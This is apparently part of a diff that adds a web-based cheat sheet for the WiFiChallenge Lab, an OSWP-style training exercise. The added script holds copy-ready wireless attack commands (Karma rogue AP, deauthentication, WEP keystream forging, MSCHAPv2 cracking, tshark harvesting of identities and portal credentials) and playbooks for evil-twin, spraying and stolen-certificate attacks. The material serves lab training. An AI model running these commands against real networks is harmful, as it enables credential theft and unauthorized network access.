+   T({id:"et2",number:"E2",title:"Karma (unknown SSID)",discovered:{},steps:[{label:"Karma-loud rogue AP",cmd:"grep -q mana_loud /tmp/network.conf || echo 'mana_loud=1' | sudo tee -a /tmp/network.conf\nsudo hostapd-mana /tmp/network.conf",what:"mana_loud=1 replies to all directed probes so any probing client associates. verify key.",success:"client associates to Karma AP",term:true}]}),
+   T({id:"et3",number:"E3",title:"asleap (MSCHAPv2 alt crack)",discovered:{},steps:[{label:"Build tables + crack",cmd:"genkeys -r {{WORDLIST}} -f dict.dat -n dict.idx\nasleap -r {{CAP}} -f dict.dat -n dict.idx",what:"Alternative to hashcat -m 5500 for a captured MSCHAPv2 challenge/response. verify.",success:"password recovered",term:false}]})
+ ]},
+ {id:"filters",name:"Wireshark / tshark filters",pc:"filters",intro:"WHEN: reading captures — each row is a ready tshark command. Set CAP in the panel.",challenges:[
+   T({id:"flt",number:"F",title:"Display-filter reference",noreset:true,discovered:{},steps:[
+     {label:"EAP identities (Enterprise domain)",cmd:"tshark -r {{CAP}} -Y 'eap.identity' -T fields -e eap.identity | sort -u",what:"Harvest DOMAIN\\user from the clear EAP outer identity.",success:"identities listed",term:false},
+     {label:"Server certificate (Enterprise)",cmd:"tshark -r {{CAP}} -Y 'eap && tls.handshake.certificate'",what:"The RADIUS server cert, sent in the clear.",success:"cert frames",term:false},
+     {label:"EAPOL handshake frames",cmd:"tshark -r {{CAP}} -Y 'eapol'",what:"The WPA 4-way handshake.",success:"EAPOL frames",term:false},
+     {label:"Beacons",cmd:"tshark -r {{CAP}} -Y 'wlan.fc.type_subtype==0x08'",what:"AP beacons (SSID, channel, crypto).",success:"beacons",term:false},
+     {label:"Probe requests",cmd:"tshark -r {{CAP}} -Y 'wlan.fc.type_subtype==0x04'",what:"What SSIDs clients are searching for.",success:"probe requests",term:false},
+     {label:"Deauth frames",cmd:"tshark -r {{CAP}} -Y 'wlan.fc.type_subtype==0x0c'",what:"Deauthentication (attacks / WIDS).",success:"deauths",term:false},
+     {label:"By BSSID",cmd:"tshark -r {{CAP}} -Y 'wlan.bssid=={{BSSID}}'",what:"All frames for one AP.",success:"filtered",term:false},
+     {label:"By client",cmd:"tshark -r {{CAP}} -Y 'wlan.sa=={{CLIENT}}'",what:"All frames from one station.",success:"filtered",term:false},
+     {label:"HTTP POST (portal creds)",cmd:"tshark -r {{CAP}} -Y 'http.request.method==\"POST\"' -T fields -e urlencoded-form.key -e urlencoded-form.value",what:"Cleartext portal logins.",success:"POST creds",term:false}]})
+ ]}
+];
+DATA.classes.push.apply(DATA.classes,B3);
+/* WEP-advanced techniques appended to the existing WEP class */
+(function(){var wep=DATA.classes.find(function(c){return c.id==="wep";});if(!wep)return;wep.challenges.push(
+ T({id:"wepcc",number:"07b",title:"No clients (ChopChop / Fragmentation)",discovered:{},steps:[
+   {label:"Fake authentication",cmd:"sudo aireplay-ng -1 0 -a {{BSSID}} -h {{MYMAC}} {{MON}}",what:"Associate your MAC ({{MYMAC}} = your {{MON}} MAC) so the AP accepts injected frames.",success:"Association successful",term:false},
+   {label:"Keystream — Fragmentation (fast)",cmd:"sudo aireplay-ng -5 -b {{BSSID}} -h {{MYMAC}} {{MON}}",what:"Recovers a PRGA .xor keystream from one packet. Faster; some APs reject it.",success:".xor saved",term:true},
+   {label:"Keystream — ChopChop (fallback)",cmd:"sudo aireplay-ng -4 -b {{BSSID}} -h {{MYMAC}} {{MON}}",what:"Decrypts one packet byte-by-byte -> .xor. Slower, more compatible.",success:".xor saved",term:true},
+   {label:"Forge an ARP from the keystream",cmd:"packetforge-ng -0 -a {{BSSID}} -h {{MYMAC}} -k 255.255.255.255 -l 255.255.255.255 -y {{XOR}} -w arp-request",what:"Build an encrypted ARP using the recovered {{XOR}} keystream.",success:"arp-request written",term:false},
+   {label:"Inject + capture IVs",cmd:"sudo airodump-ng {{MON}} -c {{CH}} --bssid {{BSSID}} -w {{EXAM_DIR}}/wep\nsudo aireplay-ng -2 -r arp-request {{MON}}",what:"The AP replies to the forged ARP, pumping fresh IVs.",success:"#Data climbing",term:true},
+   {label:"Crack",cmd:"sudo aircrack-ng {{EXAM_DIR}}/wep-01.cap",what:"~10k+ IVs -> PTW recovers the key.",success:"KEY FOUND!",term:false}]}),
+ T({id:"wepska",number:"07c",title:"Shared Key Auth (SKA) bypass",discovered:{},steps:[
+   {label:"Capture the SKA keystream (deauth)",cmd:"sudo airodump-ng {{MON}} -c {{CH}} --bssid {{BSSID}} -w {{EXAM_DIR}}/ska\nsudo aireplay-ng -0 1 -a {{BSSID}} -c {{CLIENT}} {{MON}}",what:"The shared-key 4-message exchange leaks a usable keystream (airodump saves a *.xor).",success:"*.xor saved",term:true},
+   {label:"Fake-auth using the stolen keystream",cmd:"sudo aireplay-ng -1 0 -a {{BSSID}} -h {{MYMAC}} -y {{XOR}} {{MON}}",what:"-y feeds the captured keystream so SKA association succeeds. Then ARP-replay + crack as normal.",success:"Association successful",term:false}]}),
+ T({id:"wepcl",number:"07d",title:"Client-side (Caffe-Latte / Hirte)",discovered:{},steps:[
+   {label:"Caffe-Latte fake AP",cmd:"sudo airbase-ng -c {{CH}} -e {{ESSID}} -L -W 1 {{MON}}",what:"-L caffe-latte, -W 1 WEP. The client's gratuitous ARP is flipped back to generate IVs.",success:"client ARPs flipped",term:true},
+   {label:"Hirte (alternative)",cmd:"sudo airbase-ng -c {{CH}} -e {{ESSID}} -N -W 1 {{MON}}",what:"Fragments the client's traffic to build keystream when caffe-latte stalls. verify flag.",success:"keystream built",term:true},
+   {label:"Capture + crack",cmd:"sudo airodump-ng {{MON}} -c {{CH}} --bssid {{BSSID}} -w {{EXAM_DIR}}/cl\nsudo aircrack-ng {{EXAM_DIR}}/cl-01.cap",what:"Collect IVs from the client, then crack.",success:"KEY FOUND!",term:true}]})
+);})();
+
+/* ---- engine ---- */
+const $=s=>document.querySelector(s);
+const esc=s=>String(s==null?"":s).replace(/[&<>"]/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c]));
+let VARS=Object.assign({},GLOBALS);
+try{Object.assign(VARS,JSON.parse(localStorage.getItem('wcs1-vars')||'{}'));}catch(e){}
+const saveVars=()=>{try{localStorage.setItem('wcs1-vars',JSON.stringify(VARS));}catch(e){}};
+const resolve=s=>String(s).replace(/\{\{(\w+)\}\}/g,(m,k)=>VARS[k]!=null&&VARS[k]!==""?VARS[k]:m);
+const findC=id=>DATA.classes.find(c=>c.id===id);
+let CURRENT=null; /* current challenge (for panel var scan) */
+
+function stepsOf(ch){return ch.steps.map(s=>s.ref==="RESET"?RESET:s.cmd);}
+function usedVars(ch){
+  const set=new Set(); const scan=t=>{(String(t).match(/\{\{(\w+)\}\}/g)||[]).forEach(m=>set.add(m.slice(2,-2)));};
+  if(ch) stepsOf(ch).forEach(scan); else {scan(RESET);}
+  // keep a stable, readable order
+  const order=["IFACE","MON","CONNECT_IFACE","CLIENT_IFACE","ROGUE_IFACE","AP_IFACE","DEAUTH_IFACE","DEAUTH_MON","ESSID","BSSID","CH","CLIENT","IDENTITY","PASSWORD","FREQ","GW","SERVER","PEER","COOKIE","PORTAL_USER","PORTAL_PASS","AUTH_CLIENT","PORTAL_IP","CERT_C","CERT_ST","CERT_L","CERT_O","CERT_CA_CN","CERT_CA_EMAIL","CERT_SRV_EMAIL","MYMAC","PIN","XOR","CAP","HASH","WORDLIST","EXAM_DIR"];
+  return order.filter(k=>set.has(k)).concat([...set].filter(k=>!order.includes(k)));
+}
+function renderPanel(ch){
+  const keys=usedVars(ch); $('#vcnt').textContent=`(${keys.length} on this page)`;
+  $('#vgrid').innerHTML=keys.map(k=>`<div class="vfield"><label>${k}</label><input data-k="${k}" value="${esc(VARS[k]||'')}"></div>`).join('');
+  $('#vgrid').querySelectorAll('input').forEach(i=>i.addEventListener('input',e=>{VARS[e.target.dataset.k]=e.target.value;saveVars();applyVarsToDOM();}));
+}
+function applyVarsToDOM(){
+  document.querySelectorAll('.cmd').forEach(b=>{const raw=decodeURIComponent(b.getAttribute('data-raw'));const r=resolve(raw);b.querySelector('code').textContent=r;b.querySelector('.copy').setAttribute('data-cmd',r);});
+  document.querySelectorAll('[data-vtext]').forEach(el=>{el.textContent=resolve(decodeURIComponent(el.getAttribute('data-vtext')));});
+}
+function cmdBlock(t){const r=resolve(t);return `<div class="cmd" data-raw="${encodeURIComponent(t)}"><button class="copy" data-cmd="${esc(r)}">copy</button><pre><code>${esc(r)}</code></pre></div>`;}
+function vtext(t){return `<span data-vtext="${encodeURIComponent(t)}">${esc(resolve(t))}</span>`;}
+let STAT={};try{STAT=JSON.parse(localStorage.getItem('wcs1-status')||'{}')||{};}catch(e){STAT={};}
+function saveStat(){try{localStorage.setItem('wcs1-status',JSON.stringify(STAT));}catch(e){}}
+function chProg(x){let ok=0;x.steps.forEach((s,i)=>{if(STAT[x.id+':'+i]==='ok')ok++;});return ok+'/'+x.steps.length;}
+function globalProg(){let ok=0,tot=0;DATA.classes.forEach(c=>c.challenges.forEach(x=>x.steps.forEach((s,i)=>{tot++;if(STAT[x.id+':'+i]==='ok')ok++;})));return ok+'/'+tot;}
+function findChById(id){for(const c of DATA.classes){const x=c.challenges.find(y=>y.id===id);if(x)return x;}return null;}
+function paintStat(el,st){el.classList.remove('ok','fail');el.textContent=st==='ok'?'✓ done':st==='fail'?'✗ failed':'▢ try';if(st)el.classList.add(st);}
+function updateProg(){const gp='progress '+globalProg();['#gprog','#gprog2'].forEach(id=>{const e=$(id);if(e)e.textContent=gp;});const cp=$('#chprog');if(cp&&CURRENT)cp.textContent=chProg(CURRENT)+' done';document.querySelectorAll('[data-scp]').forEach(el=>{const x=findChById(el.getAttribute('data-scp'));if(x)el.textContent=chProg(x);});}
+function statChip(sk){return `<button class="stat" data-sk="${sk}">▢ try</button>`;}
+function stepBlock(c,s,sk){
+  if(s.ref==="RESET")return `<div class="reset-block"><div class="rh">⟳ ${esc(s.label)}${statChip(sk)}</div>${cmdBlock(RESET)}<div class="ww"><span class="q">why</span><span>${esc(s.what)}</span></div><div class="succ">success: <b>${vtext(s.success)}</b></div></div>`;
+  return `<div class="step ${s.term?'term':''}${s.shortcut?' shortcut':''}" style="--pc:var(--c-${c.pc})"><div class="sh"><span class="n">${s.n}</span><span class="lbl">${esc(s.label)}</span><span class="badges">${s.term?'<span class="b-term">⚡ new terminal — keeps running</span>':''}</span>${statChip(sk)}</div>${cmdBlock(s.cmd)}<div class="ww"><span class="q">what</span><span>${vtext(s.what)}</span></div><div class="succ">success: <b>${vtext(s.success)}</b></div></div>`;
+}
+function viewChecklist(){
+  let h=`<div class="view"><nav class="crumb"><button data-nav="/">home</button><span class="sep">/</span><span class="here">Checklist / runner</span></nav><h1>Checklist — try every command</h1><p class="lede">Every scenario, every command, in order. Tap a command's chip to mark it <b>✓ done</b> / <b>✗ failed</b> as you run it — saved on this device and shown as progress. Fill your targets in the panel on any challenge page first; commands here resolve with those values.</p><div class="runbar"><button class="chkbtn" id="clrstat">clear all progress</button><span class="prog" id="gprog2"></span></div>`;
+  DATA.classes.forEach(c=>{h+=`<div class="chk-cls" style="--pc:var(--c-${c.pc})">${esc(c.name)}</div>`;c.challenges.forEach(x=>{
+    h+=`<details class="chk-sc"><summary><span class="chk-t" style="color:var(--c-${c.pc})">${esc(x.number)} · ${esc(x.title)}</span><span class="prog" data-scp="${x.id}"></span><span class="chk-open" data-nav="/${c.id}/${x.id}">open ›</span></summary>`;
+    x.steps.forEach((s,i)=>{h+=`<div class="chk-row"><span class="n">${s.ref==='RESET'?'⟳':(s.n||(i+1))}</span>${cmdBlock(s.ref==='RESET'?RESET:s.cmd)}${statChip(x.id+':'+i)}</div>`;});
+    h+=`</details>`;});});
+  h+=`<button class="back" data-nav="/">‹ back</button></div>`;return h;
+}
+function viewHome(){
+  const cards=DATA.classes.map(c=>`<button class="card" style="--pc:var(--c-${c.pc})" data-nav="/${c.id}"><div class="cn">${esc(c.name)}</div><div class="cds">${esc(c.intro.split('.')[0])}.</div><div class="cnum"><span class="tag ok">${c.challenges.length} verified</span></div></button>`).join('');
+  return `<div class="view"><div class="prompt"><span class="pr">cybershells:~$</span> wifichallenge --batch 1 (00–17)</div><h1>WiFiChallenge Lab 2.0 — 00–17</h1><p class="lede">All 18 challenges verified in-lab. Commands &amp; flags copied verbatim from <b>verify-log.md</b>. Every radio challenge opens with the RESET block; the Variables panel lists every {{VAR}} on the page and rewrites all commands live.</p>
+    <div class="protos"><div class="proto-h">▶ Pick your exam machine (choose a protocol → full step-by-step)</div><div class="pgrid">${PLAYS.map(p=>`<button class="pcard" style="--pc:var(--c-${p.pc})" data-nav="/proto/${p.id}"><b>${esc(p.name)}</b><span>${esc(p.blurb.split('.')[0])}.</span></button>`).join('')}</div></div>
+    <div class="proto-h" style="margin-top:6px">… or browse the lab by challenge number</div><div class="cards">${cards}</div>
+    <div class="dmap"><h2>Which attack? (decision map)</h2><ul>
+      <li><b>WPA / WPA2</b> → check <code>wash</code> first → WPS unlocked? pixie-dust → else PIN brute → else capture the 4-way (deauth) → crack (precompute/rules if slow).</li>
+      <li><b>WEP</b> → client present? fake-auth + ARP-replay. No client? fragmentation/chopchop → packetforge → inject. AUTH=SKA? steal the keystream first. Only a client, no AP? caffe-latte / hirte.</li>
+      <li><b>WPA3-SAE</b> → transition mode? WPA2 downgrade twin. Else wacker online brute.</li>
+      <li><b>Enterprise (MGT)</b> → recon (identity / cert / EAP). EAP-TLS only? attack the client (phishing / probed SSID). Else evil-twin: GTC → cleartext, MSCHAPv2 → crack, or relay (no crack).</li>
+      <li><b>Hidden SSID</b> → deauth a client, or mdk4 probe-bruteforce. <b>MAC filter</b> → spoof a connected client's MAC.</li>
+    </ul></div>
+    <footer>// authorized lab use only · 18/18 flags self-verified · ⚡ = run in a new terminal</footer></div>`;
+}
+function viewClass(c){
+  const cards=c.challenges.map(x=>`<button class="card" style="--pc:var(--c-${c.pc})" data-nav="/${c.id}/${x.id}"><div class="cn" style="font-size:1rem">${esc(x.number)} · ${esc(x.title)}</div><div class="cnum">${x.technique?'<span class="tag pend">technique</span>':`<span class="tag ok">✓ ${esc((x.flag||'').length>22?x.flag.slice(0,22)+'…':(x.flag||''))}</span>`}</div></button>`).join('');
+  return `<div class="view"><nav class="crumb"><button data-nav="/">home</button><span class="sep">/</span><span class="here">${esc(c.name)}</span></nav><h1 style="color:var(--c-${c.pc})">${esc(c.name)}</h1><p class="lede">${esc(c.intro)}</p><div class="cards">${cards}</div><button class="back" data-nav="/">‹ back</button></div>`;
+}
+function viewCh(c,x){
+  return `<div class="view"><nav class="crumb"><button data-nav="/">home</button><span class="sep">/</span><button data-nav="/${c.id}">${esc(c.name)}</button><span class="sep">/</span><span class="here">${esc(x.number)}</span></nav>
+  <h1 style="color:var(--c-${c.pc})">${esc(x.number)} · ${esc(x.title)}</h1>
+  <div class="meta-row"><span class="chip">${esc(c.name)}</span>${x.technique?'<span class="tag pend">technique · OSWP</span>':x.unverified?'<span class="tag pend">method ready · capture at runtime</span>':'<span class="tag ok">method verified ✓</span>'}</div>
+  <div class="flagbox${(x.unverified||x.technique)?' pend':''}"><div class="k">${x.technique?'technique · no lab flag':x.unverified?'flag · capture by running the method (not yet solved live)':'flag · verified in-lab'}</div>${x.technique?'':`<div class="v">${esc(x.flag)}</div>`}</div>
+  <button class="copyall" id="copyall">⧉ Copy ALL (run order)</button><span class="prog" id="chprog"></span>
+  ${x.steps.map((s,i)=>stepBlock(c,s,x.id+':'+i)).join('')}
+  <button class="back" data-nav="/${c.id}">‹ back to ${esc(c.name)}</button></div>`;
+}
+const PLAYS=[
+ {id:"open",name:"Open",pc:"open",blurb:"No encryption — associate and read the flag. Watch for a captive portal (MAC-spoof an authenticated client).",flow:[
+   {h:"① Join + read the flag",ref:"open/ch05"},
+   {h:"② Captive-portal bypass (if a portal blocks you)",ref:"open/ch06"}
+ ]},
+ {id:"wep",name:"WEP",pc:"wep",blurb:"Harvest IVs to recover the key, then connect. Pick the path by whether a client is present and the auth type.",flow:[
+   {h:"① Client present → fake-auth + ARP-replay",note:"fastest; ends with connect+proof",ref:"wep/ch07"},
+   {h:"② No clients → fragmentation / chopchop → forge → inject",ref:"wep/wepcc"},
+   {h:"③ AUTH = SKA → steal the keystream first",ref:"wep/wepska"},
+   {h:"④ Only a roaming client, no AP → caffe-latte / hirte",ref:"wep/wepcl"}
+ ]},
+ {id:"wps",name:"WPS",pc:"wps",blurb:"Check WPS on every WPA/WPA2 AP first — a pixie-dust hit gives the PSK in seconds.",flow:[
+   {h:"① Detect WPS APs",ref:"wps/wps1"},{h:"② Pixie-dust (offline, try first)",ref:"wps/wps2"},{h:"③ Online PIN brute (fallback)",ref:"wps/wps3"},{h:"④ Known default PIN",ref:"wps/wps4"}
+ ]},
+ {id:"wpa2psk",name:"WPA2-PSK",pc:"wpa2psk",blurb:"WPS first; else capture the 4-way handshake (deauth) or PMKID, crack, connect. No client? rogue AP. Then do the post-access tasks.",flow:[
+   {h:"① WPS first (pixie-dust)",note:"seconds if vulnerable",ref:"wps/wps2"},
+   {h:"② Capture handshake + crack",ref:"wpa2psk/ch08"},
+   {h:"③ Speed-up: precompute PMKs (airolib-ng)",ref:"crackutil/cu1"},
+   {h:"④ Speed-up: rule-based hashcat",ref:"crackutil/cu3"},
+   {h:"⑤ No client → rogue-AP captures a connecting client",ref:"wpa2psk/ch12"},
+   {h:"⑥ Post-access: reach the web flag / cookie",ref:"wpa2psk/ch10"},
+   {h:"⑦ Post-access: client isolation",ref:"wpa2psk/ch11"}
+ ]},
+ {id:"wpa3",name:"WPA3-SAE",pc:"wpa3sae",blurb:"Transition mode? WPA2 downgrade twin. Else online SAE brute (wacker). MFP (ieee80211w=2) is required to connect — the SAE connect-kit sets it.",flow:[
+   {h:"① SAE password (online brute, MFP connect)",ref:"wpa3sae/ch13"},
+   {h:"② WPA2 downgrade twin (transition mode)",ref:"wpa3sae/ch14"}
+ ]},
+ {id:"ent",name:"WPA2-Enterprise",pc:"entcred",blurb:"Recon identity/cert/EAP, then pick an attack: evil-twin (PEAP→crack or GTC→cleartext), online brute/spray, relay (no crack), hostile-portal phishing, or EAP-TLS client cert. Fill IDENTITY/BSSID/ESSID/CH/CLIENT in the panel.",flow:[
+   {h:"① Recon — users' domain / identity",ref:"entrecon/ch15"},
+   {h:"② Recon — server certificate",ref:"entrecon/ch16"},
+   {h:"③ Recon — EAP method",ref:"entrecon/ch17"},
+   {h:"④ Capture display-filters (Wireshark/tshark)",ref:"filters/flt"},
+   {h:"⑤ Evil-twin → crack MSCHAPv2 (core method)",note:"freeradius cert + hostapd-mana",ref:"entcred/ch18"},
+   {h:"⑥ GTC downgrade → cleartext password (no crack)",ref:"enttech/et1"},
+   {h:"⑦ Online brute a known user",ref:"entcred/ch19"},
+   {h:"⑧ Password spray",ref:"entspray/ch20"},
+   {h:"⑨ Relay (no crack) — tablets",ref:"entrelay/ch21"},
+   {h:"⑩ Relay (no crack) — regional",ref:"entrelay/ch22"},
+   {h:"⑪ Hostile/known-SSID phishing → NetNTLMv2",ref:"entphish/ch23"},
+   {h:"⑫ Use those creds to reach the flag",ref:"entphish/ch24"},
+   {h:"⑬ EAP-TLS: forge client cert from stolen CA",ref:"entcert/ch26"},
+   {h:"⑭ Import stolen cert → harvest Administrator",ref:"entcert/ch25"},
+   {h:"⑮ Karma (unknown SSID)",ref:"enttech/et2"},
+   {h:"⑯ asleap (MSCHAPv2 alt crack)",ref:"enttech/et3"}
+ ]},
+ {id:"ent3",name:"WPA3-Enterprise",pc:"entcert",blurb:"Same attacks as WPA2-Enterprise, but WPA3-Enterprise mandates PMF/MFP. Enable ieee80211w=2 in your rogue-AP and supplicant configs; a PMF client won't drop to plain deauth, so force re-auth via the EAP exchange or a cleaner twin. Run the WPA2-Enterprise flow with MFP on.",flow:[
+   {h:"① Recon (identity / cert / EAP) — as WPA2-Enterprise",ref:"entrecon/ch17"},
+   {h:"② Evil-twin crack (enable MFP on the twin)",ref:"entcred/ch18"},
+   {h:"③ GTC → cleartext",ref:"enttech/et1"},
+   {h:"④ EAP-TLS client cert",ref:"entcert/ch26"}
+ ]}
+];
+function viewPlay(p){
+  let h=`<div class="view"><nav class="crumb"><button data-nav="/">home</button><span class="sep">/</span><span class="here">${esc(p.name)} playbook</span></nav><h1 style="color:var(--c-${p.pc})">${esc(p.name)} — step by step</h1><p class="lede">${esc(p.blurb)}</p>`;
+  h+=`<div class="play-phase" style="--pc:var(--c-${p.pc})"><div class="ph-h">⟳ Always start here — RESET</div>${stepBlock({pc:p.pc},{ref:'RESET',label:'RESET — clean slate, resume anytime',what:'Reset the radios to a known-clean monitor state before every attempt.',success:'wlan0mon shows Mode:Monitor'},'play-'+p.id+':reset')}</div>`;
+  p.flow.forEach(f=>{const a=f.ref.split('/');const c=DATA.classes.find(z=>z.id===a[0]);const x=c&&c.challenges.find(y=>y.id===a[1]);if(!x)return;
+    h+=`<div class="play-phase" style="--pc:var(--c-${p.pc})"><div class="ph-h">${esc(f.h)}${f.note?` <span class="ph-note">${esc(f.note)}</span>`:''}<span class="ph-src" data-nav="/${a[0]}/${a[1]}">${esc(x.number)} ›</span></div>`;
+    x.steps.forEach((s,i)=>{if(s.ref==='RESET')return;h+=stepBlock(c,s,x.id+':'+i);});
+    h+=`</div>`;});
+  h+=`<button class="back" data-nav="/">‹ back</button></div>`;return h;
+}
+function route(){
+  const seg=(location.hash||'').replace(/^#\/?/,'').split('/').filter(Boolean);
+  const stage=$('#stage');let html;CURRENT=null;const _sp=document.getElementById('subpage');if(seg[0]==='oswp2'){if(_sp)_sp.hidden=false;stage.hidden=true;window.scrollTo(0,0);return;}if(_sp)_sp.hidden=true;stage.hidden=false;
+  if(!seg[0])html=viewHome();
+  else if(seg[0]==='checklist')html=viewChecklist();
+  else if(seg[0]==='proto'){const p=PLAYS.find(y=>y.id===seg[1]);if(p){const synth={id:'play-'+p.id,steps:[]};p.flow.forEach(f=>{const a=f.ref.split('/');const c=DATA.classes.find(z=>z.id===a[0]);const x=c&&c.challenges.find(y=>y.id===a[1]);if(x)x.steps.forEach(s=>{if(s.ref!=='RESET')synth.steps.push(s);});});CURRENT=synth;html=viewPlay(p);}else html=viewHome();}
+  else{const c=findC(seg[0]); if(!c)html=viewHome(); else if(!seg[1])html=viewClass(c); else{const x=c.challenges.find(y=>y.id===seg[1]); if(x){CURRENT=x;Object.assign(VARS,x.discovered||{});html=viewCh(c,x);}else html=viewClass(c);}}
+  stage.innerHTML=html;
+  stage.querySelectorAll('[data-nav]').forEach(el=>el.addEventListener('click',()=>location.hash=el.dataset.nav==='/'?'':el.dataset.nav));
+  stage.querySelectorAll('.copy').forEach(b=>b.addEventListener('click',()=>{const t=b.dataset.cmd;const d=()=>{b.textContent='copied ✓';b.classList.add('ok');setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1300);};navigator.clipboard&&navigator.clipboard.writeText?navigator.clipboard.writeText(t).then(d).catch(d):d();}));
+  const ca=$('#copyall');
+  if(ca&&CURRENT){ca.addEventListener('click',()=>{const t=CURRENT.steps.filter(s=>!s.shortcut).map(s=>resolve(s.ref==="RESET"?RESET:s.cmd)).join('\n\n');const d=()=>{const o=ca.textContent;ca.textContent='copied ✓ — whole challenge';setTimeout(()=>ca.textContent=o,1500);};navigator.clipboard&&navigator.clipboard.writeText?navigator.clipboard.writeText(t).then(d).catch(d):d();});}
+  stage.querySelectorAll('.stat').forEach(chip=>{paintStat(chip,STAT[chip.dataset.sk]);chip.addEventListener('click',e=>{e.preventDefault();e.stopPropagation();const sk=chip.dataset.sk,cur=STAT[sk];const nx=cur==='ok'?'fail':cur==='fail'?undefined:'ok';if(nx)STAT[sk]=nx;else delete STAT[sk];saveStat();paintStat(chip,nx);updateProg();});});
+  const clr=$('#clrstat');if(clr)clr.addEventListener('click',()=>{STAT={};saveStat();route();});
+  updateProg();
+  renderPanel(CURRENT);window.scrollTo(0,0);
+}
+window.addEventListener('hashchange',route);
+const INDEX=[];DATA.classes.forEach(c=>{INDEX.push({type:"class",label:c.name,sub:"",hash:`/${c.id}`,q:c.name.toLowerCase()});c.challenges.forEach(x=>INDEX.push({type:"chal",label:`${x.number} ${x.title}`,sub:x.flag,hash:`/${c.id}/${x.id}`,q:(x.number+" "+x.title+" "+x.flag+" "+c.name).toLowerCase()}));});
+const qEl=$('#q'),resEl=$('#results');let cur=[];
+qEl.addEventListener('input',e=>{const v=e.target.value.trim().toLowerCase();if(!v){resEl.hidden=true;return;}cur=INDEX.filter(x=>x.q.includes(v)).slice(0,10);resEl.hidden=false;resEl.innerHTML=cur.length?cur.map((x,i)=>`<button data-i="${i}"><span class="ty">${x.type}</span><span class="lb">${esc(x.label)}</span><span class="sb">${esc(x.sub)}</span></button>`).join(''):'<div style="padding:12px;color:var(--faint);font-family:var(--mono);font-size:.78rem">no match</div>';resEl.querySelectorAll('button').forEach(b=>b.addEventListener('click',()=>{location.hash=cur[b.dataset.i].hash;resEl.hidden=true;qEl.value='';}));});
+document.addEventListener('click',e=>{if(!e.target.closest('.search'))resEl.hidden=true;});
+$('#home').addEventListener('click',()=>location.hash='');
+const exam=$('#exam');
+function applyExam(){let on=false;try{on=localStorage.getItem('wcs1-exam')==='1';}catch(e){}document.body.classList.toggle('exam',on);if(exam)exam.textContent='Exam: '+(on?'ON':'OFF');}
+if(exam)exam.addEventListener('click',()=>{let on=false;try{on=localStorage.getItem('wcs1-exam')==='1';}catch(e){}try{localStorage.setItem('wcs1-exam',on?'0':'1');}catch(e){}applyExam();});
+const chkBtn=$('#checklist');if(chkBtn)chkBtn.addEventListener('click',()=>location.hash='checklist');
+document.querySelectorAll('#pbar [data-nav]').forEach(b=>b.addEventListener('click',()=>{location.hash=b.dataset.nav;}));
+var _sb=document.getElementById('suback');if(_sb)_sb.addEventListener('click',function(){location.hash='';});
+route();
+applyExam();
+</script>
+</body>
+</html>
